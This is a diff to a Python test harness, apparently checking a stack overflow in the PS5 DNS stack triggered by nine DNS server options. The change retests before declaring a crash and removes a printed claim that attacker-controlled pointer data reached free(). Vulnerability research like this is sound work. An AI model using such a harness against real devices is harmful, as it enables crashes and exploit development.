@@ -260,19 +260,19 @@ def test_overflow(sock, ifidx, target_ip, do_arp_scan=False):
                 status = '存活' if alive else '已宕机'
                 print(f'    [{t:2d}s] ping={status}')
             if not alive:
-                crashed = True
-                print(f'    系统于约 {t}s')
+                print(f'    {t}s 首次丢包，2s 后复测...')
                 time.sleep(2)
-                if not ping_alive(target_ip, timeout=3):
-                    print(f'    已确认：系统已宕机')
+                if ping_alive(target_ip, timeout=3):
+                    print('    已恢复（瞬时抖动），继续监控')
+                    continue
+                crashed = True
+                print(f'    系统于约 {t}s 已确认：系统已宕机')
                 break
 
         print(f'\n{"=" * 64}')
         if crashed:
             print('  结果：已确认崩溃 —— DNS 栈溢出存在')
-            print('  PS5 收到 9 个 DNS 服务器选项后崩溃。')
-            print('  FreeChunk 曾以指针 0x4141414142424242 被调用，')
-            print('  证实攻击者可控的栈数据会进入 free()。')
+            print('  PS5 收到 9 个 DNS 服务器选项后宕机（已排除瞬时丢包）。')
         else:
             print('  结果：未崩溃')
             print('  系统仍存活。可能原因：')
